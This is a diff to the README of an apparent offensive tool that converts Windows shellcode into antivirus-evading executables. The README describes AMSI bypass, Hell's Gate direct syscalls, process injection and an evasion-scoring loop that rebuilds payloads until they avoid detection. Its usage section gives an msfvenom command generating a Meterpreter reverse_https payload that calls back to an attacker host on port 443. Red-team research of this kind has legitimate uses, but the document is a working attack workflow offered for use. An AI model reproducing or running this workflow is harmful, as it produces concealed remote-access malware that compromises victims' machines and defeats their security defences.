@@ -3,6 +3,7 @@ A pipeline-based framework designed to transform raw Windows shellcode into evas
 
 ## Architecture
 The framework operates as a four-stage pipeline:
+![Architecture diagram](Architecture_diagram.jpg)
 
 - Module 1 (Template Engine): Parses raw shellcode, detects architecture (x86/x64), and generates an Intermediate Representation (IR).
 
@@ -11,6 +12,7 @@ The framework operates as a four-stage pipeline:
 - Module 3 (Loader Generator): Generates C source code integrating AMSI bypass, Direct Syscalls (Hell's Gate), and process injection techniques. Compiles the source into a Windows executable.
 
 - Module 4 (Verifier): Performs static analysis (PE headers, IAT, entropy, strings) on the generated executable. Calculates an Evasion Score and triggers a feedback loop to rebuild the payload if the score falls below a specified threshold.
+
 
 ## Prerequisites
 The environment requires the following tools:
@@ -50,6 +52,7 @@ pip install -e .
 ## Usage
 ### 1. Generate Shellcode
 Use msfvenom to create a raw payload. The EXITFUNC=thread parameter is required to ensure the loader process can perform memory cleanup after execution.
+Example
 
 ``` bash
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=192.168.56.10 LPORT=443 EXITFUNC=thread -f raw -o /tmp/payload.bin
